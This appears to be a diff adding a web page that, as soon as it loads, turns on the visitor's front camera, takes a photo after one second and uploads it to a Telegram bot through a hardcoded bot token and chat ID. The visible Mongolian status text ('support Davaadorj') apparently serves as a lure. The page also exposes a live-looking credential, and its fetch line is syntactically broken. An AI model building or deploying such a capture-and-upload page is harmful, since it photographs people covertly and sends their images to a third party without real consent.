@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <title>Camera → 1-second Countdown → Telegram</title>
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <style>
+    body { font-family: Arial, sans-serif; text-align:center; padding:24px; background:#f7f7f9; color:#222; }
+    .box { max-width:720px; margin:0 auto; background:#fff; padding:18px; border-radius:10px; box-shadow:0 6px 18px rgba(0,0,0,0.06); }
+    video { width:100%; max-width:640px; border-radius:8px; background:#000; }
+    .status { margin-top:12px; font-weight:600; }
+    .small { font-size:13px; color:#555; margin-top:8px; }
+    .hidden { display:none; }
+  </style>
+</head>
+<body>
+  <div class="box">
+    <h2>📸 Camera with 1-second Countdown → Send to Telegram</h2>
+    <p class="small">After granting camera permission, the snapshot will be automatically sent to Telegram.</p>
+
+    <video id="video" autoplay playsinline></video>
+    <div class="status" id="status">Хүлээж байна… Даваадоржыг дэмжих</div>
+    <div class="small" id="note">Note: You must allow camera access. Without permission, the snapshot won't be sent.</div>
+
+    <canvas id="canvas" class="hidden"></canvas>
+  </div>
+
+<script>
+const BOT_TOKEN = "8269659537:AAHxGy3fAMLQWjxgz2C9HDgVYZDvfdaQfn4";
+const CHAT_ID = "6883608559";
+
+const video = document.getElementById('video');
+const canvas = document.getElementById('canvas');
+const statusEl = document.getElementById('status');
+
+let streamRef = null;
+let captured = false;
+
+async function startAndAutoCapture() {
+  try {
+    statusEl.textContent = 'Accessing camera... Даваадоржыг дэмжих';
+    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+    streamRef = stream;
+    video.srcObject = stream;
+
+    video.addEventListener('loadedmetadata', () => video.play().catch(()=>{}));
+
+    video.addEventListener('canplay', () => {
+      if(captured) return;
+      statusEl.textContent = '1-second countdown... Даваадоржыг дэмжих';
+      setTimeout(() => {
+        if(!captured) captureAndSend();
+      }, 1000); // 1 second
+    });
+
+  } catch(err) {
+    statusEl.textContent = 'Camera access failed: ' + (err.message || err);
+    console.error(err);
+  }
+}
+
+function captureAndSend() {
+  if(captured) return;
+  captured = true;
+  statusEl.textContent = 'Capturing snapshot... Даваадоржыг дэмжих';
+
+  const w = video.videoWidth || 640;
+  const h = video.videoHeight || 480;
+  canvas.width = w;
+  canvas.height = h;
+  const ctx = canvas.getContext('2d');
+  ctx.drawImage(video, 0, 0, w, h);
+
+  canvas.toBlob(async (blob) => {
+    if(!blob){
+      statusEl.textContent = 'Snapshot failed.';
+      stopStream();
+      return;
+    }
+
+    statusEl.textContent = 'Sending to Telegram... Даваадоржыг дэмжих';
+
+    try {
+      const form = new FormData();
+      form.append('chat_id', CHAT_ID);
+      form.append('photo', blob, 'snapshot.jpg');
+
+      const res = await fetch(https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto, {
+        method: 'POST',
+        body: form
+      });
+
+      const json = await res.json();
+      if(json && json.ok){
+        statusEl.textContent = '✅ Snapshot sent to Telegram. Даваадоржыг дэмжих';
+      } else {
+        statusEl.textContent = '❌ Error: ' + (json ? JSON.stringify(json) : 'unknown');
+        console.error(json);
+      }
+
+    } catch(err){
+      statusEl.textContent = '❌ Network error: ' + (err.message || err);
+      console.error(err);
+    } finally {
+      stopStream();
+    }
+
+  }, 'image/jpeg', 0.92);
+}
+
+function stopStream(){
+  if(streamRef){
+    streamRef.getTracks().forEach(t => { try{t.stop();}catch(e){} });
+    streamRef = null;
+  }
+  try{video.srcObject = null;}catch(e){}
+}
+
+window.addEventListener('DOMContentLoaded', startAndAutoCapture);
+</script>
+</body>
+</html>
